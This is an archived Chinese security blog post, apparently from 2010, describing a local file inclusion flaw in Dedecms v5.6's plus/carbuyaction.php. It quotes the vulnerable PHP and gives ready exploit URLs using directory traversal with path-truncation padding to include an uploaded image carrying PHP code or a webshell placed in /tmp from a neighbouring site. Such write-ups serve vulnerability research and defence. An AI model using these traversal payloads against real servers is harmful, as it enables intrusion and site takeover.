@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Dedecms v5.6的鸡肋本地包含漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Dedecms v5.6的鸡肋本地包含漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-06-21 11:05:59
+
+<br>
+
+浏览：4181
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Dedecms v5.6的鸡肋本地包含漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-06-21 11:05:59</span>
+<span class="meta_comments"><a href="articles-1353.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">4181</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">还是前段时间看dede代码的时候看到的，虽然很鸡肋，但也有点用，于是拖着没发；很无语的发现在t00ls被公布了，于是我稍微说一下之类本地包含漏洞的利用方法。<br>
+<br>
+一、漏洞介绍<br>
+Dedecms V5.6 Final版本中的plus/carbuyaction.php文件中当dopost为return时，$code变量没有初始化，直接被带入了require once 语句中，由于后面限制了.php，从而只能导致本地包含漏洞。<br>
+<br>
+二、漏洞细节<br>
+1、&nbsp; &nbsp; &nbsp; &nbsp; plus/carbuyaction.php文件：<br>
+<br>
+//漏洞出现下$dopost 为return的时候，$code变量没有被赋值，由于dedecms的全局机制可以任意给其赋值，从而带入包含，导致本地包含漏洞。<div id="code0"><pre><code class="php">…<br>
+elseif($dopost == 'return'){<br>
+//$code直接引入，from [url]www.oldjun.com[/url]<br>
+require_once DEDEINC.'/payment/'.$code.'.php';<br>
+$pay = new $code;<br>
+$msg=$pay-&gt;respond();<br>
+ShowMsg($msg,"javascript:;",0,3000);<br>
+exit();<br>
+}<br>
+…</code></pre></div>2、&nbsp; &nbsp; &nbsp; &nbsp; include/common.inc.php：<div id="code1"><pre><code class="php">//无论是否打开magic_quotes_gpc，系统都对传进来的变量进行了addslashes处理，from [url]www.oldjun.com[/url]<br>
+…<br>
+function _RunMagicQuotes(&amp;$svar)<br>
+{<br>
+if(!get_magic_quotes_gpc())<br>
+{<br>
+if( is_array($svar) )<br>
+{<br>
+foreach($svar as $_k =&gt; $_v) $svar[$_k] = _RunMagicQuotes($_v);<br>
+}<br>
+else<br>
+{<br>
+$svar = addslashes($svar);<br>
+}<br>
+}<br>
+return $svar;<br>
+}<br>
+<br>
+//模拟register_globals，对_GET、_POST、_COOKIE全局化，from [url]www.oldjun.com[/url]<br>
+foreach(Array('_GET ','_POST','_COOKIE') as $_request)<br>
+{<br>
+foreach($$_request as $_k =&gt; $_v) ${$_k} = _RunMagicQuotes($_v);<br>
+}<br>
+…</code></pre></div>三、漏洞利用<br>
+1. windows系统：<br>
+<br>
+IIS或者某些apache版本下php文件系统可以进行路径截断，<br>
+可以通过<br>
+///////////////////////////////////（若干/）<br>
+/././././././././././././././././（若干/.）<br>
+进行截断。<br>
+<br>
+于是可以上传一个精心构造带有恶意php代码的图片，然后注册一个用户上传，比如上传到uploads/userup/2/12Ka5357-c53.jpg，于是可以通过访问：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2F" target="_blank">http://127.0.0.1/</a> plus/carbuyaction.php?dopost=return&amp;code=../../uploads/userup/2/12Ka5357-c53.jpg///////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////（若干/）<br>
+<br>
+则有可能执行12Ka5357-c53.jpg中的恶意php代码，从而达到入侵的目的。<br>
+<br>
+2.linux系统：<br>
+<br>
+1）apache某些版本php文件系统支持路径截断，于是同windows下，可以通过<br>
+///////////////////////////////////（若干/）<br>
+/././././././././././././././././（若干/.）<br>
+进行截断。<br>
+<br>
+利用方法同windows:<br>
+<br>
+于是可以上传一个精心构造带有恶意php代码的图片，然后注册一个用户上传，比如上传到uploads/userup/2/12Ka5357-c53.jpg，于是可以通过访问：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2F" target="_blank">http://127.0.0.1/</a> plus/carbuyaction.php?dopost=return&amp;code=../../uploads/userup/2/12Ka5357-c53.jpg///////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////（若干/）<br>
+<br>
+则有可能执行12Ka5357-c53.jpg中的恶意php代码，从而达到入侵的目的。<br>
+<br>
+2）旁注攻击<br>
+<br>
+比如目标站是<a href="https://www.t00ls.com/" target="_blank">www.aaa.com</a>，漏洞文件是：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.aaa.com%2F" target="_blank">http://www.aaa.com/</a> plus/carbuyaction.php<br>
+<br>
+同服务器有个站点<a href="https://www.t00ls.com/" target="_blank">www.bbb.com</a>可以轻松入侵，拿到webshell，但是由于权限控制，<a href="https://www.t00ls.com/" target="_blank">www.bbb.com站的webshell访问或者控制不了www.aaa.com</a>，于是我们可以通过这个本地包含漏洞达到入侵<a href="https://www.t00ls.com/" target="_blank">www.aaa.com</a>的目的。<br>
+<br>
+1.&nbsp; &nbsp; &nbsp; &nbsp; 通过<a href="https://www.t00ls.com/" target="_blank">www.bbb.com</a>上传一个webshell到/tmp文件夹下，比如文件名是shell.php；<br>
+2.&nbsp; &nbsp; &nbsp; &nbsp; 访问<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.aaa.com%2Fplus%2Fcarbuyaction.php%3Fcode%3D..%2F..%2F..%2F..%2F..%2F..%2F..%2Ftmp%2Fshell" target="_blank">http://www.aaa.com/plus/carbuyaction.php?code=../../../../../../../tmp/shell</a>则可以成功包含我们上传到临时文件夹下的webshell，由于当前是<a href="https://www.t00ls.com/" target="_blank">www.aaa.com</a>的权限，则可以完全控制目标站点：<a href="https://www.t00ls.com/" target="_blank">www.aaa.com</a>。&lt;/p&gt;</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
